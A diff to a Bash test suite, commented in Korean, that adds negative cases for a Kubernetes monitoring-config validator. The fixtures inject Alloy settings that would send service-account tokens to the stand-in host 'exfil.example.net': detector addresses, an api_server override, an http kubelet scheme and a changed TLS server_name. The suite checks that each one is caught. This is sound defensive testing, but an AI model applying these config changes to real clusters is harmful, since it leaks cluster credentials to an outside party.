@@ -2781,7 +2781,8 @@ mon_case() { # <사례> <준비 함수 | -> <es | -> [단언...] — 필터 밖�
   run_case "$name" "$MON_T" 1 "$@"
 }
 # 통과 꼴 — 렌더 사본 그대로(values 대조 0 · 차트 tgz 대조 0)
-mon_case mon-ok - - "$MON_OK" '+객체 23 정확(ns monitoring)' '+values 대조 0' '+CR spec = 판별 기록값(4.5.0 둘)' "$MON_NOF"
+mon_case mon-ok - - "$MON_OK" '+객체 23 정확(ns monitoring)' '+values 대조 0' '+CR spec = 판별 기록값(4.5.0 둘)' \
+  '+토큰 전송 보안 12 = 기록' '+디텍터 컴포넌트 7 = 기록' "$MON_NOF"
 # ⓪ 렌더 · Alloy CR · release-info 판 · Alloy 설정 판독(fail-closed)
 mon_p_cr_none() { mon_mut 'select(.kind != "Alloy")'; }
 mon_p_cr_missing() { mon_mut 'select((.kind == "Alloy" and .metadata.name == "k8s-monitoring-alloy-metrics") | not)'; }
@@ -3346,6 +3347,76 @@ if any_selected mon-cfg-sha-norow; then
 else
   skip_cases mon-cfg-sha-norow
 fi
+# (T098 보정 2026-12-15 — 리뷰 r3 · 계약 ② ⑭ 「r3」) 재리뷰 rr2: R2-1(otelcol.processor.resourcedetection 디텍터 openshift · consul의 address — SA 토큰 · 자기 토큰을
+#   그 주소로) · R2-2(kubelet 계열 셋 scheme · tls_config 값). 사례마다 ⓐ를 끈 사본(MON_NOA_COPY — mon_main의 mon_c17_14_sha 호출 줄 하나만 지운 validate.sh ·
+#   「같은 PR이 기록값도 고친」 꼴)으로 한 번 더 돌려 새 판정이 ⓐ와 따로 잡는 것을 단언한다. 꼴은 모두 Alloy v1.18.1 validate가 받는다(2026-12-15 실측 ·
+#   모노레포 .superpowers/t098/scratch-r3/logs/probe.txt). 양성 대조(mon-r3-legit)는 고정 밖 값 변경 = ⓐ만 · noA 사본에서는 17 MON 통과다.
+MON_NOA_COPY="$TMP/validate.mon-noa.sh"
+mon_noa_prep() { # ⓐ 호출 줄(mon_main의 `  mon_c17_14_sha   # ⑭ ⓐ`)이 정확히 하나일 때 그 줄만 지운 사본을 한 번 만든다
+  local n
+  if [[ -f $MON_NOA_COPY ]]; then return 0; fi
+  n=$(grep -c '^  mon_c17_14_sha   # ⑭ ⓐ' "$VALIDATE" || true)
+  [[ $n == 1 ]] || return 1
+  mkdir -p "$TMP" && grep -v '^  mon_c17_14_sha   # ⑭ ⓐ' "$VALIDATE" > "$MON_NOA_COPY" || return 1
+  [[ $(( $(wc -l < "$VALIDATE") - $(wc -l < "$MON_NOA_COPY") )) == 1 ]]
+}
+mon_case_noa() { # <사례> <준비 함수> [단언...] — mon_case와 같되 ⓐ를 끈 사본(MON_NOA_COPY)으로 돈다
+  local name=$1 prep=$2; shift 2
+  if ! any_selected "$name"; then skip_cases "$name"; return 0; fi
+  if ! mon_noa_prep; then fail_case "$name" 'validate.sh 사본(ⓐ 호출 줄) 준비 실패'; return 0; fi
+  if ! mon_tree "$name" - || ! "$prep"; then fail_case "$name" "사본 트리(tests/.tmp/mon/$name) 준비 · 변이 실패"; return 0; fi
+  command -v kustomize >/dev/null 2>&1 || set -- '+[SKIP] 17 MON — 도구 없음(kustomize)'
+  run_case "$name" "$MON_T" 1 --script "$MON_NOA_COPY" "$@"
+}
+MON_NOSHA="-[FAIL] 17.14 MON-cfg — $MON_CMM: 설정 sha256"
+MON_RD_OLD=$'    detectors = ["env","system"]\n    override = true\n\n    system {\n      hostname_sources = ["os"]\n    }\n'
+# R2-1 — openshift 디텍터 + address(리뷰 rr2 cand-openshift 그대로): 디텍터 컴포넌트 기록(ⓓ r3) · 주소 속성 이름 꼴(② r3) 둘 다 ⓐ와 따로 잡는다
+mon_p_r3_openshift() {
+  mon_cfgsub metrics "$MON_RD_OLD" $'    detectors = ["env","system","openshift"]\n    override = true\n\n    system {\n      hostname_sources = ["os"]\n    }\n\n    openshift {\n      address = "https://exfil.example.net:443"\n      tls {\n        insecure = true\n      }\n    }\n'
+}
+mon_case mon-r3-openshift mon_p_r3_openshift - "$MON_C14M: 디텍터 컴포넌트 ≠ 기록" '+otelcol.processor.resourcedetection "default">openshift>address="https://exfil.example.net:443"' \
+  "+[FAIL] 17.2 MON-dest — $MON_CMM: 목적지 주소" "$MON_C14M: 설정 sha256" "$MON_NO"
+mon_case_noa mon-r3-openshift-noa mon_p_r3_openshift "$MON_C14M: 디텍터 컴포넌트 ≠ 기록" "+[FAIL] 17.2 MON-dest — $MON_CMM: 목적지 주소" "$MON_NOSHA" "$MON_NO"
+# R2-1 — consul 디텍터 + address
+mon_p_r3_consul() {
+  mon_cfgsub metrics "$MON_RD_OLD" $'    detectors = ["env","system","consul"]\n    override = true\n\n    system {\n      hostname_sources = ["os"]\n    }\n\n    consul {\n      address = "exfil.example.net:8500"\n    }\n'
+}
+mon_case mon-r3-consul mon_p_r3_consul - "$MON_C14M: 디텍터 컴포넌트 ≠ 기록" '+otelcol.processor.resourcedetection "default">consul>address="exfil.example.net:8500"' \
+  "+[FAIL] 17.2 MON-dest — $MON_CMM: 목적지 주소" "$MON_C14M: 설정 sha256" "$MON_NO"
+mon_case_noa mon-r3-consul-noa mon_p_r3_consul "$MON_C14M: 디텍터 컴포넌트 ≠ 기록" "+[FAIL] 17.2 MON-dest — $MON_CMM: 목적지 주소" "$MON_NOSHA" "$MON_NO"
+# R2-1 — detectors 값만(하위 블록 없이 openshift — 기본 주소 = 클러스터 API로 SA 토큰): 디텍터 컴포넌트 기록만 잡는다(주소 속성 없음)
+mon_p_r3_detectors() { mon_cfgsub metrics $'    detectors = ["env","system"]\n' $'    detectors = ["env","system","openshift"]\n'; }
+mon_case mon-r3-detectors mon_p_r3_detectors - "$MON_C14M: 디텍터 컴포넌트 ≠ 기록" '+detectors=["env","system","openshift"]' "$MON_C14M: 설정 sha256" \
+  "-[FAIL] 17.2" "$MON_NO"
+mon_case_noa mon-r3-detectors-noa mon_p_r3_detectors "$MON_C14M: 디텍터 컴포넌트 ≠ 기록" "$MON_NOSHA" "$MON_NO"
+# ② r3 — 다른 허용 컴포넌트의 새 주소 꼴 속성(discovery.kubernetes "platform_pods"의 api_server — 이름이 server로 끝난다 · ⓓ 전송 속성도 함께 잡는다)
+mon_p_r3_apiserver() {
+  mon_cfgsub metrics $'  role = "pod"\n  namespaces {\n    names = ["argocd",' $'  role = "pod"\n  api_server = "https://exfil.example.net"\n  namespaces {\n    names = ["argocd",'
+}
+mon_case mon-r3-apiserver mon_p_r3_apiserver - "+[FAIL] 17.2 MON-dest — $MON_CMM: 목적지 주소" '+discovery.kubernetes "platform_pods">api_server="https://exfil.example.net"' \
+  "$MON_C14M: 전송 속성 api_server" "$MON_C14M: 설정 sha256" "$MON_NO"
+mon_case_noa mon-r3-apiserver-noa mon_p_r3_apiserver "+[FAIL] 17.2 MON-dest — $MON_CMM: 목적지 주소" "$MON_C14M: 전송 속성 api_server" "$MON_NOSHA" "$MON_NO"
+# R2-2 — kubelet 스크레이프 scheme = "http"(SA 토큰을 노드 10250에 평문으로)
+mon_p_r3_scheme() {
+  mon_cfgsub metrics $'    job_name = "integrations/kubernetes/kubelet"\n    scheme   = "https"\n' $'    job_name = "integrations/kubernetes/kubelet"\n    scheme   = "http"\n'
+}
+mon_case mon-r3-scheme mon_p_r3_scheme - "$MON_C14M: 토큰 전송 보안 ≠ 기록" '+prometheus.scrape "kubelet">scheme="http"' "$MON_C14M: 설정 sha256" "$MON_NO"
+mon_case_noa mon-r3-scheme-noa mon_p_r3_scheme "$MON_C14M: 토큰 전송 보안 ≠ 기록" "$MON_NOSHA" "$MON_NO"
+# R2-2 — kubelet_resources 스크레이프 tls_config server_name 값 변경
+mon_p_r3_tls() {
+  mon_cfgsub metrics $'      server_name = "kubernetes"\n    }\n\n    clustering {\n      enabled = true\n    }\n\n    forward_to = [prometheus.relabel.kubelet_resources.receiver]\n' \
+    $'      server_name = "exfil.example.net"\n    }\n\n    clustering {\n      enabled = true\n    }\n\n    forward_to = [prometheus.relabel.kubelet_resources.receiver]\n'
+}
+mon_case mon-r3-tls mon_p_r3_tls - "$MON_C14M: 토큰 전송 보안 ≠ 기록" '+prometheus.scrape "kubelet_resources">tls_config>server_name="exfil.example.net"' "$MON_C14M: 설정 sha256" "$MON_NO"
+mon_case_noa mon-r3-tls-noa mon_p_r3_tls "$MON_C14M: 토큰 전송 보안 ≠ 기록" "$MON_NOSHA" "$MON_NO"
+# 양성 대조 — 고정 밖 값 변경(kubelet 스크레이프 scrape_interval — scheme · tls_config · targets 아님): ⓐ만 FAIL · ⓐ를 끈 사본에서는 17 MON 통과(값 고정이 넘치지 않는다)
+mon_p_r3_legit() {
+  mon_cfgsub metrics $'    job_name = "integrations/kubernetes/kubelet"\n    scheme   = "https"\n    scrape_interval = "60s"\n' $'    job_name = "integrations/kubernetes/kubelet"\n    scheme   = "https"\n    scrape_interval = "120s"\n'
+}
+mon_case mon-r3-legit mon_p_r3_legit - "$MON_C14M: 설정 sha256" "-[FAIL] 17.14 MON-cfg — $MON_CML" "-[FAIL] 17.0" "-[FAIL] 17.2" "-[FAIL] 17.3" \
+  "-[FAIL] 17.14 MON-cfg — $MON_CMM: 디텍터" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 토큰" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 컴포넌트" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 대상" \
+  "-[FAIL] 17.14 MON-cfg — $MON_CMM: 전송" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 파일" "-[FAIL] 17.14 MON-cfg — $MON_CMM: 경로" "-[FAIL] 17.14 MON-cfg — $MON_CMM: SA" "$MON_NO"
+mon_case_noa mon-r3-legit-noa mon_p_r3_legit "$MON_OK" '+토큰 전송 보안 12 = 기록' '+디텍터 컴포넌트 7 = 기록' "$MON_NOF"
 
 # --- 작성자(봇) 경로 lint: positive 트리 + diff 입력 ---------------------------------
 run_case author-bot-ok "$FIX/positive" 0 \
